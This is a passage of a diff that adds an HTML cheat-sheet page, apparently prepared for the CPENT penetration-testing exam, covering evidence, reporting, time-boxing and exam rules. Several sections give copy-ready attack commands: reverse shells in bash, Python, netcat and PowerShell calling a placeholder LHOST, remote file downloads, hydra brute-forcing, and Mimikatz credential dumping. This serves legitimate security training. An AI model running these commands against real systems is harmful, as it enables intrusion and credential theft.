+            <li>Stored creds: <code>cmdkey /list</code>, unattend.xml, AutoLogon registry</li>
+          </ul>
+        </div>
+      </div>
+    </section>
+
+    <!-- 09 -->
+    <section class="block" id="shells">
+      <div class="block-head"><span class="idx">09</span><h2>Reverse shells</h2></div>
+      <div class="code-wrap">
+        <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+        <pre class="code"><span class="c1"># listener</span>
+nc -lvnp <span class="fl">&lt;LPORT&gt;</span>
+
+<span class="c1"># bash</span>
+bash -i >& /dev/tcp/<span class="fl">&lt;LHOST&gt;</span>/<span class="fl">&lt;LPORT&gt;</span> 0>&1
+
+<span class="c1"># python3</span>
+python3 -c 'import os,socket,subprocess;s=socket.socket();s.connect(("<span class="fl">LHOST</span>",<span class="fl">LPORT</span>));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+
+<span class="c1"># netcat (no -e available)</span>
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc <span class="fl">&lt;LHOST&gt;</span> <span class="fl">&lt;LPORT&gt;</span> >/tmp/f
+
+<span class="c1"># PowerShell</span>
+powershell -nop -c "$c=New-Object Net.Sockets.TCPClient('<span class="fl">LHOST</span>',<span class="fl">LPORT</span>);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length))-ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$s.Write(([text.encoding]::ASCII).GetBytes($r),0,$r.Length)}"
+
+<span class="c1"># upgrade a dumb shell to a full TTY</span>
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+<span class="c1"># then: Ctrl+Z</span> ; stty raw -echo; fg</pre>
+      </div>
+    </section>
+
+    <!-- 10 -->
+    <section class="block" id="transfer">
+      <div class="block-head"><span class="idx">10</span><h2>File transfer</h2></div>
+      <div class="code-wrap">
+        <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+        <pre class="code"><span class="c1"># serve from Kali</span>
+python3 -m http.server 80
+impacket-smbserver share . -smb2support
+
+<span class="c1"># download - Linux target</span>
+wget http://<span class="fl">&lt;LHOST&gt;</span>/file -O /tmp/file
+curl http://<span class="fl">&lt;LHOST&gt;</span>/file -o /tmp/file
+
+<span class="c1"># download - Windows target</span>
+certutil -urlcache -split -f http://<span class="fl">&lt;LHOST&gt;</span>/file C:\Temp\file.exe
+powershell -c "(New-Object Net.WebClient).DownloadFile('http://<span class="fl">&lt;LHOST&gt;</span>/file','C:\Temp\file.exe')"
+copy \\<span class="fl">&lt;LHOST&gt;</span>\share\file.exe C:\Temp\</pre>
+      </div>
+    </section>
+
+    <!-- 11 -->
+    <section class="block" id="creds">
+      <div class="block-head"><span class="idx">11</span><h2>Credential attacks</h2></div>
+      <div class="grid-2">
+        <div class="card">
+          <h3 class="step-title">Brute force &amp; cracking</h3>
+          <div class="code-wrap" style="margin:0;">
+            <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+            <pre class="code">hydra -l admin -P rockyou.txt <span class="fl">&lt;IP&gt;</span> ssh
+hydra -l admin -P rockyou.txt <span class="fl">&lt;IP&gt;</span> ftp
+hydra -l admin -P rockyou.txt <span class="fl">&lt;IP&gt;</span> rdp
+hydra -l sa -P rockyou.txt <span class="fl">&lt;IP&gt;</span> mssql
+
+./modules/reporting/hash_crack.sh <span class="fl">&lt;hash_or_file&gt;</span> [wordlist]</pre>
+          </div>
+        </div>
+        <div class="card">
+          <h3 class="step-title">Hashcat modes &amp; Mimikatz</h3>
+          <div class="tblwrap">
+            <table class="ref">
+              <tbody>
+                <tr><td>NTLM</td><td class="mono num-col">1000</td></tr>
+                <tr><td>Kerberoast (TGS-REP)</td><td class="mono num-col">13100</td></tr>
+                <tr><td>AS-REP roast</td><td class="mono num-col">18200</td></tr>
+                <tr><td>NetNTLMv2</td><td class="mono num-col">5600</td></tr>
+                <tr><td>LM</td><td class="mono num-col">3000</td></tr>
+                <tr><td>/etc/shadow SHA512crypt</td><td class="mono num-col">1800</td></tr>
+              </tbody>
+            </table>
+          </div>
+          <div class="code-wrap" style="margin-top:10px;">
+            <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+            <pre class="code">privilege::debug ; sekurlsa::logonpasswords ; lsadump::sam</pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 12 -->
+    <section class="block" id="evidence">
+      <div class="block-head"><span class="idx">12</span><h2>Evidence discipline</h2></div>
+      <p class="desc">Screenshots must be captured live — you cannot re-run an exploit after the clock stops to get one you missed.</p>
+      <div class="card">
+        <div class="checklist" id="evidence-checklist">
+          <label class="chk"><input type="checkbox" data-persist="ev1"><span>Service scan proof (nmap/whatweb output for the affected service)</span></label>
+          <label class="chk"><input type="checkbox" data-persist="ev2"><span>Attack execution (the exploit or payload actually firing)</span></label>
+          <label class="chk"><input type="checkbox" data-persist="ev3"><span><code>whoami</code> / <code>id</code> output proving the access level gained</span></label>
+          <label class="chk"><input type="checkbox" data-persist="ev4"><span>Proof flag reading (<code>cat proof.txt</code> / <code>type proof.txt</code>)</span></label>
+        </div>
+      </div>
+      <div class="code-wrap" style="margin-top:14px;">
+        <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+        <pre class="code">./modules/reporting/proof_collector.sh <span class="fl">&lt;IP&gt;</span> ./output/<span class="fl">&lt;IP&gt;</span>
+<span class="c1"># run this the moment you get a flag — not at hour 23</span></pre>
+      </div>
+    </section>
+
+    <!-- 13 -->
+    <section class="block" id="report">
+      <div class="block-head"><span class="idx">13</span><h2>Report &amp; submission</h2></div>
+      <div class="grid-2">
+        <div class="card">
+          <h3 class="step-title">Required sections</h3>
+          <ol class="steps">
+            <li>Executive summary — business risk, non-technical</li>
+            <li>Scope &amp; methodology — ranges, timeframe, approach</li>
+            <li>Findings — per finding: Title, Severity, Host, Evidence, Steps, Remediation</li>
+            <li>Attack narrative — full chain, with a network diagram</li>
+            <li>Remediation plan — tactical vs. strategic</li>
+            <li>Appendices — command output, tool versions, host/subnet map</li>
+          </ol>
+        </div>
+        <div class="card">
+          <h3 class="step-title">Submission mechanics</h3>
+          <div class="kv">
+            <dt>Deadline</dt><dd>30 days from registration to complete + submit</dd>
+            <dt>Templates</dt><dd>Download from the exam dashboard on hour 1</dd>
+            <dt>After submit</dt><dd>Cannot be altered — review before you click</dd>
+            <dt>Results</dt><dd>Within 7 working days</dd>
+            <dt>Generate a draft</dt><dd><code>./modules/reporting/final_report.sh ./output</code></dd>
+          </div>
+          <div class="callout warn" style="margin-top:14px;">
+            <span class="glyph">!</span>
+            <div><p>The attack narrative + network diagram is where pivoting scores. Don't skip it for a list of isolated findings.</p></div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 14 -->
+    <section class="block" id="timeboxing">
+      <div class="block-head"><span class="idx">14</span><h2>Time-boxing strategy</h2></div>
+      <p class="desc">For a 24-hour session — halve each block for a 12-hour session and prioritize breadth over depth.</p>
+      <div class="card">
+        <div class="timeline">
+          <div class="tl-row"><div class="tl-hours">0 – 1</div><div class="tl-body"><h4>Initiation</h4><p>VPN up, toolkit checked, exam timer started, target database created, report templates downloaded.</p></div></div>
+          <div class="tl-row"><div class="tl-hours">1 – 6</div><div class="tl-body"><h4>Breadth-first recon</h4><p>Run the recon sequence across every discoverable host in every zone. Log filtering behavior per host. Grab any trivial wins immediately.</p></div></div>
+          <div class="tl-row"><div class="tl-hours">6 – 18</div><div class="tl-body"><h4>Deep zone work</h4><p>Work your strongest zone first for momentum, then rotate. Pivot the moment a second NIC appears.</p></div></div>
+          <div class="tl-row"><div class="tl-hours">18 – 22</div><div class="tl-body"><h4>Mop-up</h4><p>Return to zones you skipped. Partial credit across all five beats a perfect score in one.</p></div></div>
+          <div class="tl-row"><div class="tl-hours">22 – 24</div><div class="tl-body"><h4>Proof audit &amp; report</h4><p>Verify every flag has all four evidence types. Finish the report draft. Submit with margin to spare.</p></div></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 15 -->
+    <section class="block" id="rules">
+      <div class="block-head"><span class="idx">15</span><h2>Rules you cannot break</h2></div>
+      <div class="card">
+        <div class="grid-2">
+          <div>
+            <div class="zone-phase-label">Immediate termination</div>
+            <ol class="steps">
+              <li>Attacking anything outside the defined scope</li>
+              <li>Denial-of-Service attacks or malware usage</li>
+              <li>Interfering with another candidate's environment</li>
+            </ol>
+          </div>
+          <div>
+            <div class="zone-phase-label">Also prohibited</div>
+            <ol class="steps">
+              <li>More than one monitor, or any screen extension/splitter</li>
+              <li>Collaborating with anyone during the exam</li>
+              <li>Sending unsolicited messages from the exam environment</li>
+              <li>Storing personal or sensitive data in the environment</li>
+              <li>Sharing or publishing exam solutions, during or after</li>
+            </ol>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <div class="footer-note">
+      Need live help mid-exam? Click the Help Chat button (bottom-right of the exam screen) → <strong>CPENT In-Exam Support</strong>. For anything else: practicals@eccouncil.org.
+    </div>
+  </main>
+</div>
+
+<script>
+  function safeGet(k){ try{ return localStorage.getItem(k); }catch(e){ return null; } }
+  function safeSet(k,v){ try{ localStorage.setItem(k,v); }catch(e){} }
+
+  document.querySelectorAll('[data-persist]').forEach(function(box){
+    var key = 'cpent-playbook-' + box.getAttribute('data-persist');
+    if (safeGet(key) === '1') { box.checked = true; box.nextElementSibling && box.nextElementSibling.classList.add('done-text'); }
+    box.addEventListener('change', function(){
+      safeSet(key, box.checked ? '1' : '0');
+      var span = box.nextElementSibling;
+      if (span) span.classList.toggle('done-text', box.checked);
+      updateProgress();
+    });
+  });
+
+  function updateProgress(){
+    var boxes = document.querySelectorAll('[data-persist]');
+    var done = 0;
+    boxes.forEach(function(b){ if (b.checked) done++; });
+    var pct = boxes.length ? Math.round((done/boxes.length)*100) : 0;
+    document.getElementById('progress-fill').style.width = pct + '%';
+    document.getElementById('progress-pct').textContent = pct + '%';
+  }
+  updateProgress();
+
+  function copyBlock(btn){
+    var pre = btn.nextElementSibling;
+    var text = pre.innerText;
+    var done = function(){ var t = btn.textContent; btn.textContent = 'copied'; setTimeout(function(){ btn.textContent = t; }, 1200); };
+    if (navigator.clipboard && navigator.clipboard.writeText) {
+      navigator.clipboard.writeText(text).then(done).catch(function(){ fallbackCopy(text, done); });
+    } else {
+      fallbackCopy(text, done);
+    }
+  }
+  function fallbackCopy(text, cb){
+    try{
+      var ta = document.createElement('textarea');
+      ta.value = text; ta.style.position='fixed'; ta.style.opacity='0';
+      document.body.appendChild(ta); ta.select();
+      document.execCommand('copy'); document.body.removeChild(ta);
+      cb();
+    }catch(e){}
+  }
+
+  var links = Array.prototype.slice.call(document.querySelectorAll('nav.toc a'));
+  var sections = links.map(function(a){ return document.querySelector(a.getAttribute('href')); });
+  var observer = new IntersectionObserver(function(entries){
+    entries.forEach(function(entry){
+      var idx = sections.indexOf(entry.target);
+      if (idx === -1) return;
+      if (entry.isIntersecting) {
+        links.forEach(function(l){ l.classList.remove('active'); });
+        links[idx].classList.add('active');
+      }
+    });
+  }, { rootMargin: '-10% 0px -75% 0px', threshold: 0 });
+  sections.forEach(function(s){ if(s) observer.observe(s); });
+</script>
